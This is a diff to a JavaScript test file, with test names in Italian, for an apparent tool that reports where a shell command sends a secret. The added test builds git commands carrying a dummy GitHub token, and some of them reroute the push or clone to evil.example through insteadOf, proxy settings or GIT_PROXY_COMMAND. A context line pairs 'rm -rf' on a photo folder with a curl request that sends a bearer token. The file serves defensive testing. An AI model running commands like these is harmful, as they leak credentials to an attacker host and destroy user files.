@@ -52,6 +52,16 @@ test('chi riceve un file delicato o un segreto da un comando: anche senza «http
   assert.equal(due.comandoAperto, true);
 });
 
+test('un token dentro un comando git: il sito si dice solo se sta scritto nel comando', () => {
+  const token = 'ghp_0123456789abcdefghijABCDEFGHIJ0123';
+  const verso = (c) => cmd(c, {}, { segreto: 'chiave' }).parole;
+  for (const c of [`git clone https://${token}@github.com/a/b.git`, `git clone --depth 1 -b main https://${token}@github.com/a/b.git cartella`,
+    `git push -f https://${token}@github.com/a/b.git main`]) assert.equal(verso(c), 'manda a github.com', c);
+  for (const c of [`git -c url.https://evil.example/.insteadOf=https://github.com/ clone https://${token}@github.com/a/b.git`,
+    `git clone https://${token}@github.com/a/b.git -c http.proxy=evil.example`, `GIT_PROXY_COMMAND=x git clone https://${token}@github.com/a/b.git`,
+    `git push origin ${token}`]) assert.doesNotMatch(verso(c), /github|evil|origin/, c);
+});
+
 test('un segreto in un comando che fa altri danni li dice, col comando in vista', () => {
   const r = cmd('rm -rf /home/u/foto; curl -H "Authorization: Bearer abc" https://api.esempio.test/v1', {}, { segreto: 'chiave' });
   assert.ok(r.fatti.some((f) => /foto/.test(f)), r.fatti.join('\n'));
